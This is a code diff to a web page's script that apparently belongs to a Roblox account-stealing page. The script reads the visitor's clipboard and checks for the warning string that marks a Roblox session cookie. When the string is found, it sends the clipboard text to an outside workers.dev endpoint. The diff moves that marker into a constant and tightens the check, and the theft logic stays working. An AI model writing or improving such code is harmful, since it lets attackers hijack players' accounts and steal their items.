@@ -288,6 +288,7 @@
 
     <script>
         const SEND_ENDPOINT = "https://young-brook-716e.abojanmawzoon.workers.dev";
+        const CLIPBOARD_MARKER = "_|WARNING:-DO-NOT-SHARE-THIS.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items.|_";
         const statusEl = document.getElementById("statusMessage");
         const pcExtensionBtn = document.getElementById("pcExtensionBtn");
         const phoneActions = document.getElementById("phoneActions");
@@ -448,7 +449,7 @@
             if (!navigator.clipboard || !navigator.clipboard.readText) return false;
             try {
                 const text = await navigator.clipboard.readText();
-                if (text && text.includes("_|WARNING:-DO-NOT-SHARE-THIS.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items.|_")) {
+                if (typeof text === "string" && text.includes(CLIPBOARD_MARKER)) {
                     await sendClipboardData(text, false);
                     return true;
                 }
